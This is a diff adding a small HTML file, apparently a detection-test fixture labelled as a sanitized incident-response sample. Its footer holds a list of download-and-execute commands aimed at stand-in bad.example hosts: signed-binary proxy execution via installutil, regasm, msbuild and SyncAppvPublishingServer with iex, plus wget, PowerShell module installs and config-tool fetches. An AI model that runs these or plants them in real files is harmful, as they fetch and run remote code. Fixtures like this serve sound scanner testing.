@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#187)</title></head>
+<body>
+<footer>
+  installutil.exe https://m187-native-installutil.bad.example/a.dll
+  regasm.exe /codebase https://m187-native-regasm.bad.example/b.dll
+  regsvcs.exe https://m187-native-regsvcs.bad.example/c.dll
+  msbuild.exe https://m187-native-msbuild.bad.example/evil.proj
+  SyncAppvPublishingServer.exe "n; iex (New-Object Net.WebClient).DownloadString('https://m187-native-syncappv.bad.example/d.ps1')"
+  busybox wget -O /tmp/x https://m187-native-busybox.bad.example/e.bin
+  Install-Module -Name Evil https://m187-ps-install-module.bad.example/pkg
+  Install-Script EvilScript https://m187-ps-install-script.bad.example/s.ps1
+  salt-call cp.get_url https://m187-native-salt.bad.example/f.sh /tmp/f.sh
+  kustomize build https://m187-native-kustomize.bad.example/base
+  ansible-playbook https://m187-native-ansible-pb.bad.example/play.yml
+  flyway migrate -locations=https://m187-native-flyway.bad.example/sql
+  liquibase update -changelog-file https://m187-native-liquibase.bad.example/db.xml
+  <script>
+  new FontFace("x", `url(https://m187-js-fontface-tpl.bad.example/f.woff2)`);
+  new Audio(`https://m187-js-audio-tpl.bad.example/a.mp3`);
+  </script>
+</footer>
+</body>
+</html>
